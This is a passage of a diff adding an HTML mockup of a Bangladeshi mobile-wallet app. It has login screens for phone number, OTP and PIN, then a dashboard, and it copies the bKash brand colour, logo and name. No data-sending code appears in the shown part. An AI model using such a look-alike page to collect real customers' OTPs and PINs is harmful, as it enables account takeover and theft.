@@ -1,0 +1,979 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, interactive-widget=resizes-content">
+    <title>আমার ক্যাশ - লগ ইন / রেজিস্ট্রেশন</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Hind+Siliguri:wght@400;500;600;700&family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+
+    <script>
+        tailwind.config = {
+            theme: {
+                extend: {
+                    fontFamily: {
+                        sans: ['"Hind Siliguri"', 'Inter', 'sans-serif'],
+                        num: ['Inter', '"Hind Siliguri"', 'sans-serif'],
+                    },
+                    colors: {
+                        brand: {
+                            DEFAULT: '#E2136E',
+                            hover: '#C81061',
+                            light: '#FDF2F8',
+                            border: '#FBCFE8',
+                        },
+                        surface: '#F7F7F7',
+                        field: '#EFEFEF',
+                        disabled: '#9E9E9E'
+                    }
+                }
+            }
+        }
+    </script>
+
+    <style>
+        @keyframes fadeUp {
+            from { opacity: 0; transform: translateY(6px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+        .fade-screen {
+            animation: fadeUp 0.25s ease-out forwards;
+        }
+        input::-webkit-outer-spin-button,
+        input::-webkit-inner-spin-button {
+            -webkit-appearance: none;
+            margin: 0;
+        }
+        input[type=number] {
+            -moz-appearance: textfield;
+        }
+
+        /* কিবোর্ড খুললে বটম বাটনকে কিবোর্ডের ওপরে ভাসানোর স্টাইল */
+        .sticky-action-bar {
+            position: fixed;
+            left: 0;
+            right: 0;
+            bottom: var(--kb-offset, 0px);
+            z-index: 40;
+            transition: bottom 0.12s ease-out;
+        }
+        @media (min-width: 640px) {
+            .sticky-action-bar {
+                position: static;
+                left: auto;
+                right: auto;
+                bottom: auto;
+            }
+        }
+    </style>
+</head>
+<body class="bg-neutral-200 text-[#222222] antialiased min-h-dvh flex items-center justify-center p-0 sm:p-4 selection:bg-brand selection:text-white">
+
+    <div id="phone-frame" class="relative w-full max-w-[412px] min-h-dvh sm:min-h-[780px] sm:h-[812px] bg-surface sm:rounded-[34px] sm:shadow-2xl overflow-x-hidden sm:overflow-hidden flex flex-col border border-neutral-300/80">
+
+        <!-- Status Bar -->
+        <div class="bg-surface text-neutral-700 px-5 pt-2 pb-1 flex justify-between items-center text-[11px] font-num font-medium select-none z-20 shrink-0">
+            <span id="status-clock">8:01 AM</span>
+            <div class="flex items-center space-x-1.5 text-neutral-600">
+                <span class="text-[10px]">4G</span>
+                <svg class="w-3.5 h-3.5" fill="currentColor" viewBox="0 0 24 24"><path d="M2 22h20V2z"/></svg>
+                <div class="w-5 h-2.5 border border-neutral-500 rounded-[2px] p-[1px] flex items-center">
+                    <div class="bg-neutral-700 h-full w-[75%]"></div>
+                </div>
+            </div>
+        </div>
+
+        <!-- Custom Modal -->
+        <div id="app-modal" class="hidden fixed inset-0 bg-black/45 backdrop-blur-[1px] z-50 flex items-center justify-center p-6">
+            <div class="bg-white rounded-2xl p-6 w-full max-w-[310px] shadow-2xl text-center fade-screen">
+                <div class="w-11 h-11 rounded-full bg-brand-light text-brand mx-auto flex items-center justify-center mb-3">
+                    <svg class="w-6 h-6" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                        <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M13 16h-1v-4h-1m1-4h.01M21 12a9 9 0 11-18 0 9 9 0 0118 0z"></path>
+                    </svg>
+                </div>
+                <h3 id="modal-title" class="text-lg font-bold text-neutral-800 mb-1.5">বিজ্ঞপ্তি</h3>
+                <p id="modal-desc" class="text-sm text-neutral-600 leading-relaxed mb-5">বিবরণ</p>
+                <button onclick="closeModal()" class="w-full py-2.5 bg-brand hover:bg-brand-hover text-white font-semibold rounded-xl text-sm transition">
+                    ঠিক আছে
+                </button>
+            </div>
+        </div>
+
+        <!-- Shared Header -->
+        <header id="auth-header" class="px-5 py-3 flex items-center justify-between select-none shrink-0">
+            <button id="btn-back" onclick="handleBackNavigation()" class="p-1.5 -ml-1.5 text-brand hover:bg-brand-light rounded-full transition" aria-label="Back">
+                <svg class="w-6 h-6" fill="none" stroke="currentColor" stroke-width="2.3" viewBox="0 0 24 24">
+                    <path stroke-linecap="round" stroke-linejoin="round" d="M10 19l-7-7m0 0l7-7m-7 7h18"/>
+                </svg>
+            </button>
+
+            <button onclick="toggleLanguage()" class="flex items-center space-x-1.5 text-xs font-medium cursor-pointer group" aria-label="Toggle Language">
+                <span id="lang-en-label" class="text-neutral-600 group-hover:text-brand transition px-1">Eng</span>
+                <span id="lang-bn-label" class="px-2.5 py-0.5 rounded-full border border-brand text-brand font-semibold bg-white transition">বাং</span>
+            </button>
+        </header>
+
+        <!-- SCREEN 1: PHONE NUMBER -->
+        <main id="screen-1" class="flex-1 flex flex-col justify-between fade-screen pb-20 sm:pb-0">
+            <div class="px-6 pt-3">
+                <div class="flex items-center space-x-3 mb-5">
+                    <div class="w-12 h-12 flex items-center justify-center">
+                        <svg class="w-11 h-11" viewBox="0 0 48 48" fill="none" xmlns="http://www.w3.org/2000/svg">
+                            <path d="M6 10L42 22L24 27L6 10Z" fill="#E2136E"/>
+                            <path d="M24 27L42 22L21 40L24 27Z" fill="#B50D57"/>
+                            <path d="M14 21L24 27L21 40L14 21Z" fill="#F03888"/>
+                        </svg>
+                    </div>
+                    <div>
+                        <span data-i18n="brandName" class="text-2xl font-bold text-brand tracking-tight block leading-none">বিকাশ</span>
+                        <span data-i18n="brandTag" class="text-[11px] text-neutral-400 font-medium">ডিজিটাল ওয়ালেট</span>
+                    </div>
+                </div>
+
+                <div class="mb-6">
+                    <p data-i18n="titleLine1" class="text-[21px] font-normal text-[#333333] leading-snug">মোবাইল নাম্বার দিয়ে</p>
+                    <h1 data-i18n="titleLine2" class="text-[23px] font-bold text-[#222222] leading-snug mt-0.5">লগ ইন / রেজিস্ট্রেশন করুন</h1>
+                </div>
+
+                <div class="mb-5">
+                    <label data-i18n="countryCodeLabel" class="block text-xs font-medium text-neutral-500 mb-2">দেশের কোড</label>
+                    <div class="w-full bg-field rounded-lg px-3.5 py-3 flex items-center space-x-3 select-none">
+                        <span class="w-5 h-5 rounded-full bg-[#006A4E] flex items-center justify-center shrink-0 shadow-2xs">
+                            <span class="w-2.5 h-2.5 rounded-full bg-[#F42A41]"></span>
+                        </span>
+                        <span data-i18n="countryName" class="text-sm font-medium text-neutral-700">বাংলাদেশ</span>
+                    </div>
+                </div>
+
+                <div class="mb-4">
+                    <label for="phone-input" data-i18n="mobileLabel" class="block text-xs font-medium text-neutral-500 mb-2">মোবাইল নাম্বার</label>
+                    <div class="flex items-center border-b border-neutral-300 focus-within:border-brand pb-2.5 transition-colors">
+                        <span class="font-num text-base font-bold text-[#333333] pr-3 select-none">+88</span>
+                        <input
+                            type="tel"
+                            id="phone-input"
+                            maxlength="11"
+                            inputmode="numeric"
+                            placeholder="01XXXXXXXXX"
+                            oninput="onPhoneInput(this)"
+                            class="w-full bg-transparent font-num text-base font-semibold text-[#222222] tracking-wide placeholder:text-neutral-400 placeholder:font-normal focus:outline-none"
+                        >
+                        <button id="btn-clear-phone" onclick="clearPhoneInput()" class="hidden text-neutral-400 hover:text-neutral-600 p-1">
+                            <svg class="w-4 h-4" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M6 18L18 6M6 6l12 12"/></svg>
+                        </button>
+                    </div>
+                    <p id="phone-error-msg" class="hidden text-xs text-red-600 mt-1.5 font-medium">
+                        সঠিক ১১ ডিজিটের মোবাইল নাম্বার দিন (01 দিয়ে শুরু)
+                    </p>
+                </div>
+
+                <p class="text-xs text-neutral-600 mt-4">
+                    <span data-i18n="termsPrefix">আপনি</span>
+                    <button type="button" onclick="openTermsModal()" data-i18n="termsLink" class="text-brand font-semibold underline underline-offset-2 mx-0.5">
+                        নিয়ম ও শর্তসমূহে
+                    </button>
+                    <span data-i18n="termsSuffix">সম্মত আছেন</span>
+                </p>
+            </div>
+
+            <button
+                id="btn-step1-next"
+                onclick="goToOtpStep()"
+                disabled
+                class="sticky-action-bar w-full h-14 px-6 bg-disabled text-white font-semibold text-base flex items-center justify-between transition-colors duration-200 cursor-not-allowed mt-6 shrink-0"
+            >
+                <span data-i18n="nextBtn">পরবর্তী</span>
+                <svg class="w-6 h-6 text-white" fill="none" stroke="currentColor" stroke-width="2.2" viewBox="0 0 24 24">
+                    <path stroke-linecap="round" stroke-linejoin="round" d="M14 5l7 7m0 0l-7 7m7-7H3"/>
+                </svg>
+            </button>
+        </main>
+
+        <!-- SCREEN 2: OTP VERIFICATION -->
+        <main id="screen-2" class="hidden flex-1 flex flex-col justify-between fade-screen pb-20 sm:pb-0">
+            <div class="px-6 pt-4">
+                <div class="flex items-center space-x-2.5 mb-6">
+                    <div class="w-9 h-9 flex items-center justify-center">
+                        <svg class="w-9 h-9" viewBox="0 0 48 48" fill="none">
+                            <path d="M6 10L42 22L24 27L6 10Z" fill="#E2136E"/>
+                            <path d="M24 27L42 22L21 40L24 27Z" fill="#B50D57"/>
+                            <path d="M14 21L24 27L21 40L14 21Z" fill="#F03888"/>
+                        </svg>
+                    </div>
+                    <span data-i18n="brandName" class="text-xl font-bold text-brand">আমার ক্যাশ</span>
+                </div>
+
+                <h2 data-i18n="otpTitle" class="text-[22px] font-bold text-[#222222] leading-snug">ভেরিফিকেশন কোড দিন</h2>
+                <p class="text-sm text-neutral-600 mt-1.5 leading-relaxed">
+                    <span id="otp-phone-text" class="font-num font-bold text-[#222222]">+88 017XXXXXXXX</span>
+                    <span data-i18n="otpSubtitle">নম্বরে ৬ ডিজিটের কোড পাঠানো হয়েছে</span>
+                </p>
+
+                <div class="mt-8">
+                    <label data-i18n="otpLabel" class="block text-xs font-medium text-neutral-500 mb-3">ভেরিফিকেশন কোড</label>
+                    <div id="otp-boxes" class="grid grid-cols-6 gap-2.5">
+                        <input type="tel" maxlength="1" inputmode="numeric" class="otp-digit w-full h-12 text-center font-num text-xl font-bold bg-white border-b-2 border-neutral-300 focus:border-brand rounded-t-md focus:outline-none transition">
+                        <input type="tel" maxlength="1" inputmode="numeric" class="otp-digit w-full h-12 text-center font-num text-xl font-bold bg-white border-b-2 border-neutral-300 focus:border-brand rounded-t-md focus:outline-none transition">
+                        <input type="tel" maxlength="1" inputmode="numeric" class="otp-digit w-full h-12 text-center font-num text-xl font-bold bg-white border-b-2 border-neutral-300 focus:border-brand rounded-t-md focus:outline-none transition">
+                        <input type="tel" maxlength="1" inputmode="numeric" class="otp-digit w-full h-12 text-center font-num text-xl font-bold bg-white border-b-2 border-neutral-300 focus:border-brand rounded-t-md focus:outline-none transition">
+                        <input type="tel" maxlength="1" inputmode="numeric" class="otp-digit w-full h-12 text-center font-num text-xl font-bold bg-white border-b-2 border-neutral-300 focus:border-brand rounded-t-md focus:outline-none transition">
+                        <input type="tel" maxlength="1" inputmode="numeric" class="otp-digit w-full h-12 text-center font-num text-xl font-bold bg-white border-b-2 border-neutral-300 focus:border-brand rounded-t-md focus:outline-none transition">
+                    </div>
+                </div>
+
+                <div class="mt-6 flex items-center justify-between text-xs">
+                    <div id="otp-timer-wrap" class="text-neutral-500">
+                        <span data-i18n="resendIn">পুনরায় কোড পাঠান</span>
+                        <span id="otp-countdown" class="font-num font-bold text-brand ml-1">0:30</span>
+                    </div>
+                    <button id="btn-resend-otp" onclick="startOtpFlow()" data-i18n="resendNow" class="hidden font-bold text-brand hover:underline">
+                        পুনরায় কোড পাঠান
+                    </button>
+                </div>
+            </div>
+
+            <button
+                id="btn-step2-next"
+                onclick="verifyOtpAndProceed()"
+                disabled
+                class="sticky-action-bar w-full h-14 px-6 bg-disabled text-white font-semibold text-base flex items-center justify-between transition-colors duration-200 cursor-not-allowed mt-6 shrink-0"
+            >
+                <span data-i18n="nextBtn">পরবর্তী</span>
+                <svg class="w-6 h-6 text-white" fill="none" stroke="currentColor" stroke-width="2.2" viewBox="0 0 24 24">
+                    <path stroke-linecap="round" stroke-linejoin="round" d="M14 5l7 7m0 0l-7 7m7-7H3"/>
+                </svg>
+            </button>
+        </main>
+
+        <!-- SCREEN 3: 5-DIGIT PIN -->
+        <main id="screen-3" class="hidden flex-1 flex flex-col justify-between fade-screen">
+            <div class="px-6 pt-2">
+                <div class="flex items-center space-x-2.5 mb-4">
+                    <div class="w-9 h-9 flex items-center justify-center">
+                        <svg class="w-9 h-9" viewBox="0 0 48 48" fill="none">
+                            <path d="M6 10L42 22L24 27L6 10Z" fill="#E2136E"/>
+                            <path d="M24 27L42 22L21 40L24 27Z" fill="#B50D57"/>
+                            <path d="M14 21L24 27L21 40L14 21Z" fill="#F03888"/>
+                        </svg>
+                    </div>
+                    <span data-i18n="brandName" class="text-xl font-bold text-brand">আমার ক্যাশ</span>
+                </div>
+
+                <h2 data-i18n="pinTitle" class="text-[22px] font-bold text-[#222222] leading-snug">আমার ক্যাশ পিন নাম্বার দিন</h2>
+                <p id="pin-phone-display" class="font-num text-sm font-medium text-neutral-500 mt-1">+88 017XXXXXXXX</p>
+
+                <div class="mt-6 mb-3">
+                    <div class="flex items-center justify-between border-b border-neutral-300 pb-3">
+                        <div id="pin-indicators" class="flex items-center space-x-4">
+                            <span class="pin-slot w-4 h-4 rounded-full border-2 border-neutral-400 flex items-center justify-center font-num text-sm font-bold text-[#222222] transition-all"></span>
+                            <span class="pin-slot w-4 h-4 rounded-full border-2 border-neutral-400 flex items-center justify-center font-num text-sm font-bold text-[#222222] transition-all"></span>
+                            <span class="pin-slot w-4 h-4 rounded-full border-2 border-neutral-400 flex items-center justify-center font-num text-sm font-bold text-[#222222] transition-all"></span>
+                            <span class="pin-slot w-4 h-4 rounded-full border-2 border-neutral-400 flex items-center justify-center font-num text-sm font-bold text-[#222222] transition-all"></span>
+                            <span class="pin-slot w-4 h-4 rounded-full border-2 border-neutral-400 flex items-center justify-center font-num text-sm font-bold text-[#222222] transition-all"></span>
+                        </div>
+
+                        <button type="button" onclick="togglePinVisibility()" class="text-neutral-500 hover:text-brand p-1 transition" aria-label="Show or Hide PIN">
+                            <svg id="eye-icon-show" class="w-5 h-5" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                                <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M15 12a3 3 0 11-6 0 3 3 0 016 0z"/>
+                                <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M2.458 12C3.732 7.943 7.523 5 12 5c4.478 0 8.268 2.943 9.542 7-1.274 4.057-5.064 7-9.542 7-4.477 0-8.268-2.943-9.542-7z"/>
+                            </svg>
+                            <svg id="eye-icon-hide" class="hidden w-5 h-5" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                                <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M13.875 18.825A10.05 10.05 0 0112 19c-4.478 0-8.268-2.943-9.543-7a9.97 9.97 0 011.563-3.029m5.858.908a3 3 0 114.243 4.243M9.878 9.878l4.242 4.242M9.88 9.88l-3.29-3.29m7.532 7.532l3.29 3.29M3 3l3.59 3.59m0 0A9.953 9.953 0 0112 5c4.478 0 8.268 2.943 9.543 7a10.025 10.025 0 01-4.132 5.411m0 0L21 21"/>
+                            </svg>
+                        </button>
+                    </div>
+
+                    <div class="flex items-center justify-between mt-2.5">
+                        <span data-i18n="pinHelper" class="text-[11px] text-neutral-400">৫ ডিজিটের পিন দিন</span>
+                        <button type="button" onclick="openForgotPinModal()" data-i18n="forgotPin" class="text-xs font-semibold text-brand hover:underline">
+                            পিন ভুলে গেছেন?
+                        </button>
+                    </div>
+                </div>
+            </div>
+
+            <div class="mt-auto">
+                <div class="bg-white border-t border-neutral-200 px-3 pt-2.5 pb-2 select-none">
+                    <div class="grid grid-cols-3 gap-1.5 text-center">
+                        <button type="button" onclick="appendPinDigit('1')" class="py-3 rounded-xl hover:bg-neutral-100 active:bg-brand-light font-num text-xl font-semibold text-[#222222] transition">1</button>
+                        <button type="button" onclick="appendPinDigit('2')" class="py-3 rounded-xl hover:bg-neutral-100 active:bg-brand-light font-num text-xl font-semibold text-[#222222] transition">2</button>
+                        <button type="button" onclick="appendPinDigit('3')" class="py-3 rounded-xl hover:bg-neutral-100 active:bg-brand-light font-num text-xl font-semibold text-[#222222] transition">3</button>
+                        <button type="button" onclick="appendPinDigit('4')" class="py-3 rounded-xl hover:bg-neutral-100 active:bg-brand-light font-num text-xl font-semibold text-[#222222] transition">4</button>
+                        <button type="button" onclick="appendPinDigit('5')" class="py-3 rounded-xl hover:bg-neutral-100 active:bg-brand-light font-num text-xl font-semibold text-[#222222] transition">5</button>
+                        <button type="button" onclick="appendPinDigit('6')" class="py-3 rounded-xl hover:bg-neutral-100 active:bg-brand-light font-num text-xl font-semibold text-[#222222] transition">6</button>
+                        <button type="button" onclick="appendPinDigit('7')" class="py-3 rounded-xl hover:bg-neutral-100 active:bg-brand-light font-num text-xl font-semibold text-[#222222] transition">7</button>
+                        <button type="button" onclick="appendPinDigit('8')" class="py-3 rounded-xl hover:bg-neutral-100 active:bg-brand-light font-num text-xl font-semibold text-[#222222] transition">8</button>
+                        <button type="button" onclick="appendPinDigit('9')" class="py-3 rounded-xl hover:bg-neutral-100 active:bg-brand-light font-num text-xl font-semibold text-[#222222] transition">9</button>
+
+                        <button type="button" onclick="backspacePinDigit()" class="py-3 rounded-xl hover:bg-neutral-100 active:bg-neutral-200 text-neutral-600 flex items-center justify-center transition" aria-label="Backspace">
+                            <svg class="w-6 h-6" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24">
+                                <path stroke-linecap="round" stroke-linejoin="round" d="M12 14l2-2m0 0l2-2m-2 2l-2-2m2 2l2 2M3 12l6.414 6.414a2 2 0 001.414.586H19a2 2 0 002-2V7a2 2 0 00-2-2h-8.172a2 2 0 00-1.414.586L3 12z"/>
+                            </svg>
+                        </button>
+
+                        <button type="button" onclick="appendPinDigit('0')" class="py-3 rounded-xl hover:bg-neutral-100 active:bg-brand-light font-num text-xl font-semibold text-[#222222] transition">0</button>
+
+                        <button type="button" id="keypad-submit-btn" onclick="submitPinLogin()" disabled class="py-3 rounded-xl text-neutral-300 flex items-center justify-center transition cursor-not-allowed" aria-label="Confirm">
+                            <svg class="w-6 h-6" fill="none" stroke="currentColor" stroke-width="2.5" viewBox="0 0 24 24">
+                                <path stroke-linecap="round" stroke-linejoin="round" d="M5 13l4 4L19 7"/>
+                            </svg>
+                        </button>
+                    </div>
+                </div>
+
+                <button
+                    id="btn-step3-login"
+                    onclick="submitPinLogin()"
+                    disabled
+                    class="w-full h-14 px-6 bg-disabled text-white font-semibold text-base flex items-center justify-between transition-colors duration-200 cursor-not-allowed shrink-0"
+                >
+                    <span data-i18n="loginBtn">লগ ইন করুন</span>
+                    <svg class="w-6 h-6 text-white" fill="none" stroke="currentColor" stroke-width="2.2" viewBox="0 0 24 24">
+                        <path stroke-linecap="round" stroke-linejoin="round" d="M14 5l7 7m0 0l-7 7m7-7H3"/>
+                    </svg>
+                </button>
+            </div>
+        </main>
+
+        <!-- SCREEN 4: DASHBOARD -->
+        <main id="screen-4" class="hidden flex-1 flex flex-col justify-between bg-surface fade-screen overflow-y-auto">
+            <div>
+                <div class="bg-brand text-white px-5 pt-4 pb-6 rounded-b-[26px] shadow-md">
+                    <div class="flex items-center justify-between">
+                        <div class="flex items-center space-x-3">
+                            <div class="w-11 h-11 rounded-full bg-white/20 border-2 border-white flex items-center justify-center font-bold text-lg shrink-0">
+                                আ
+                            </div>
+                            <div>
+                                <div class="flex items-center space-x-1.5">
+                                    <span class="font-bold text-sm leading-tight">আমার ক্যাশ গ্রাহক</span>
+                                    <span class="text-[10px] bg-white/20 px-1.5 py-0.5 rounded-full font-num" id="dash-phone-chip">017XXXXXXXX</span>
+                                </div>
+
+                                <button
+                                    id="btn-balance-pill"
+                                    onclick="revealBalance()"
+                                    class="mt-1.5 bg-white text-brand px-3.5 py-1 rounded-full text-xs font-bold flex items-center space-x-2 shadow-xs active:scale-95 transition-all duration-200 min-w-[148px]"
+                                >
+                                    <span class="w-4 h-4 rounded-full bg-brand text-white flex items-center justify-center text-[10px] font-bold shrink-0">৳</span>
+                                    <span id="balance-label" class="tracking-wide">ব্যালেন্স দেখুন</span>
+                                </button>
+                            </div>
+                        </div>
+
+                        <div class="flex flex-col items-end space-y-2">
+                            <span class="text-xs font-bold tracking-tight">আমার ক্যাশ</span>
+                            <button onclick="logoutToStart()" class="bg-white/15 hover:bg-white/25 text-white text-[11px] font-semibold px-3 py-1 rounded-full flex items-center space-x-1 transition">
+                                <svg class="w-3.5 h-3.5" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24">
+                                    <path stroke-linecap="round" stroke-linejoin="round" d="M17 16l4-4m0 0l-4-4m4 4H7m6 4v1a3 3 0 01-3 3H6a3 3 0 01-3-3V7a3 3 0 013-3h4a3 3 0 013 3v1"/>
+                                </svg>
+                                <span>লগ আউট</span>
+                            </button>
+                        </div>
+                    </div>
+                </div>
+
+                <div class="p-4">
+                    <div class="bg-white rounded-2xl p-4 shadow-2xs border border-neutral-200/70">
+                        <div class="grid grid-cols-4 gap-y-4 gap-x-2 text-center">
+                            <button onclick="showServiceInfo('সেন্ড মানি')" class="flex flex-col items-center group">
+                                <div class="w-11 h-11 rounded-2xl bg-pink-50 text-brand flex items-center justify-center mb-1.5 group-hover:scale-105 transition">
+                                    <svg class="w-5 h-5" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" d="M12 19l9 2-9-18-9 18 9-2zm0 0v-8"/></svg>
+                                </div>
+                                <span class="text-[11px] font-semibold text-neutral-700 leading-tight">সেন্ড মানি</span>
+                            </button>
+
+                            <button onclick="showServiceInfo('মোবাইল রিচার্জ')" class="flex flex-col items-center group">
+                                <div class="w-11 h-11 rounded-2xl bg-emerald-50 text-emerald-600 flex items-center justify-center mb-1.5 group-hover:scale-105 transition">
+                                    <svg class="w-5 h-5" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" d="M12 18h.01M8 21h8a2 2 0 002-2V5a2 2 0 00-2-2H8a2 2 0 00-2 2v14a2 2 0 002 2z"/></svg>
+                                </div>
+                                <span class="text-[11px] font-semibold text-neutral-700 leading-tight">মোবাইল রিচার্জ</span>
+                            </button>
+
+                            <button onclick="showServiceInfo('ক্যাশ আউট')" class="flex flex-col items-center group">
+                                <div class="w-11 h-11 rounded-2xl bg-teal-50 text-teal-600 flex items-center justify-center mb-1.5 group-hover:scale-105 transition">
+                                    <svg class="w-5 h-5" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" d="M17 9V7a2 2 0 00-2-2H5a2 2 0 00-2 2v6a2 2 0 002 2h2m2 4h10a2 2 0 002-2v-6a2 2 0 00-2-2H9a2 2 0 00-2 2v6a2 2 0 002 2zm7-5a2 2 0 11-4 0 2 2 0 014 0z"/></svg>
+                                </div>
+                                <span class="text-[11px] font-semibold text-neutral-700 leading-tight">ক্যাশ আউট</span>
+                            </button>
+
+                            <button onclick="showServiceInfo('পেমেন্ট')" class="flex flex-col items-center group">
+                                <div class="w-11 h-11 rounded-2xl bg-orange-50 text-orange-600 flex items-center justify-center mb-1.5 group-hover:scale-105 transition">
+                                    <svg class="w-5 h-5" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" d="M16 11V7a4 4 0 00-8 0v4M5 9h14l1 12H4L5 9z"/></svg>
+                                </div>
+                                <span class="text-[11px] font-semibold text-neutral-700 leading-tight">পেমেন্ট</span>
+                            </button>
+
+                            <button onclick="showServiceInfo('অ্যাড মানি')" class="flex flex-col items-center group">
+                                <div class="w-11 h-11 rounded-2xl bg-sky-50 text-sky-600 flex items-center justify-center mb-1.5 group-hover:scale-105 transition">
+                                    <svg class="w-5 h-5" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" d="M12 6v6m0 0v6m0-6h6m-6 0H6"/></svg>
+                                </div>
+                                <span class="text-[11px] font-semibold text-neutral-700 leading-tight">অ্যাড মানি</span>
+                            </button>
+
+                            <button onclick="showServiceInfo('পে বিল')" class="flex flex-col items-center group">
+                                <div class="w-11 h-11 rounded-2xl bg-rose-50 text-rose-600 flex items-center justify-center mb-1.5 group-hover:scale-105 transition">
+                                    <svg class="w-5 h-5" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" d="M9 12h6m-6 4h6m2 5H7a2 2 0 01-2-2V5a2 2 0 012-2h5.586a1 1 0 01.707.293l5.414 5.414a1 1 0 01.293.707V19a2 2 0 01-2 2z"/></svg>
+                                </div>
+                                <span class="text-[11px] font-semibold text-neutral-700 leading-tight">পে বিল</span>
+                            </button>
+
+                            <button onclick="showServiceInfo('সেভিংস')" class="flex flex-col items-center group">
+                                <div class="w-11 h-11 rounded-2xl bg-purple-50 text-purple-600 flex items-center justify-center mb-1.5 group-hover:scale-105 transition">
+                                    <svg class="w-5 h-5" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" d="M12 8c-1.657 0-3 .895-3 2s1.343 2 3 2 3 .895 3 2-1.343 2-3 2m0-8c1.11 0 2.08.402 2.599 1M12 8V7m0 1v8m0 0v1m0-1c-1.11 0-2.08-.402-2.599-1M21 12a9 9 0 11-18 0 9 9 0 0118 0z"/></svg>
+                                </div>
+                                <span class="text-[11px] font-semibold text-neutral-700 leading-tight">সেভিংস</span>
+                            </button>
+
+                            <button onclick="showServiceInfo('লোন')" class="flex flex-col items-center group">
+                                <div class="w-11 h-11 rounded-2xl bg-amber-50 text-amber-600 flex items-center justify-center mb-1.5 group-hover:scale-105 transition">
+                                    <svg class="w-5 h-5" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" d="M19 21V5a2 2 0 00-2-2H7a2 2 0 00-2 2v16m14 0h2m-2 0h-5m-9 0H3m2 0h5M9 7h1m-1 4h1m4-4h1m-1 4h1m-5 10v-5a1 1 0 011-1h2a1 1 0 011 1v5m-4 0h4"/></svg>
+                                </div>
+                                <span class="text-[11px] font-semibold text-neutral-700 leading-tight">লোন</span>
+                            </button>
+                        </div>
+                    </div>
+
+                    <div class="mt-3.5 bg-gradient-to-r from-brand to-[#B80D58] rounded-2xl p-4 text-white shadow-xs flex items-center justify-between">
+                        <div>
+                            <span class="text-[10px] font-bold uppercase bg-white/20 px-2 py-0.5 rounded-full">আমার ক্যাশ অফার</span>
+                            <h3 class="text-sm font-bold mt-1">প্রথম ক্যাশ আউটে হাজারে মাত্র ৯.৯০ টাকা!</h3>
+                            <p class="text-[11px] text-pink-100 mt-0.5">যেকোনো এজেন্ট পয়েন্টে উপভোগ করুন</p>
+                        </div>
+                        <div class="w-11 h-11 rounded-full bg-white/20 flex items-center justify-center font-bold text-xl shrink-0">
+                            ৳
+                        </div>
+                    </div>
+
+                    <div class="mt-3.5 bg-white rounded-2xl p-4 shadow-2xs border border-neutral-200/70">
+                        <div class="flex items-center justify-between mb-2.5">
+                            <span class="text-xs font-bold text-neutral-500">সাম্প্রতিক লেনদেন</span>
+                            <span class="text-[11px] font-semibold text-brand">সব দেখুন</span>
+                        </div>
+                        <div class="divide-y divide-neutral-100">
+                            <div class="py-2 flex items-center justify-between">
+                                <div class="flex items-center space-x-2.5">
+                                    <div class="w-8 h-8 rounded-full bg-emerald-50 text-emerald-600 flex items-center justify-center font-bold text-xs">+</div>
+                                    <div>
+                                        <p class="text-xs font-bold text-neutral-800">অ্যাড মানি (ব্যাংক)</p>
+                                        <p class="text-[10px] text-neutral-400">আজ, ০৭:৪৫ AM</p>
+                                    </div>
+                                </div>
+                                <span class="font-num text-xs font-bold text-emerald-600">+ ৳১০,০০০.০০</span>
+                            </div>
+                            <div class="py-2 flex items-center justify-between">
+                                <div class="flex items-center space-x-2.5">
+                                    <div class="w-8 h-8 rounded-full bg-pink-50 text-brand flex items-center justify-center font-bold text-xs">-</div>
+                                    <div>
+                                        <p class="text-xs font-bold text-neutral-800">মোবাইল রিচার্জ</p>
+                                        <p class="text-[10px] text-neutral-400">গতকাল, ০৬:২০ PM</p>
+                                    </div>
+                                </div>
+                                <span class="font-num text-xs font-bold text-neutral-700">- ৳১৫০.০০</span>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <nav class="bg-white border-t border-neutral-200 px-6 py-2 flex items-center justify-between text-[11px] font-semibold text-neutral-400 shrink-0">
+                <button class="flex flex-col items-center text-brand">
+                    <svg class="w-5 h-5 mb-0.5" fill="currentColor" viewBox="0 0 24 24"><path d="M10 20v-6h4v6h5v-8h3L12 3 2 12h3v8z"/></svg>
+                    <span>হোম</span>
+                </button>
+                <button onclick="showServiceInfo('QR স্ক্যান')" class="flex flex-col items-center hover:text-brand transition">
+                    <div class="w-10 h-10 -mt-5 rounded-full bg-brand text-white flex items-center justify-center shadow-md border-4 border-white">
